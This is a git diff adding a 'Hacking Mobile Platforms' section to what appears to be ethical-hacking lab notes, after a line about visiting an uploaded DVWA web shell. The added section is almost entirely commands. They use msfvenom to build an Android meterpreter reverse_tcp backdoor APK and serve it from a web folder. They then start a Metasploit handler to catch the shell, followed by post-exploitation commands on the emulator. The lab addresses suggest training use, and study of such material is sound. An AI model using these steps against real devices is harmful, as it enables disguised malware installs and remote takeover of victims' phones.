@@ -561,3 +561,33 @@ Repeat the steps but:
 ```
 
 - Visit http://10.10.1.22:8080/dvwa/hackable/uploads/shell.php
+
+# Hacking Mobile Platforms
+
+```bash
+service postgresql start
+
+msfvenom -p android/meterpreter/reverse_tcp --platform android -a dalvik LHOST=10.10.1.13 R > Desktop/Backdoor.apk
+
+# start HTTPD and share Backdoor.apk
+cp /root/Desktop/Backdoor.apk /var/www/html/share
+
+msfconsole
+
+use exploit/multi/handler
+set payload android/meterpreter/reverse_tcp
+set LHOST 10.10.1.13
+show options
+exploit -j -z
+
+# Download Backdoor.apk in Android Emulator and install it.
+
+sessions -i 1
+
+sysinfo
+ipconfig
+pwd
+cd /sdcard
+pwd
+ps
+```
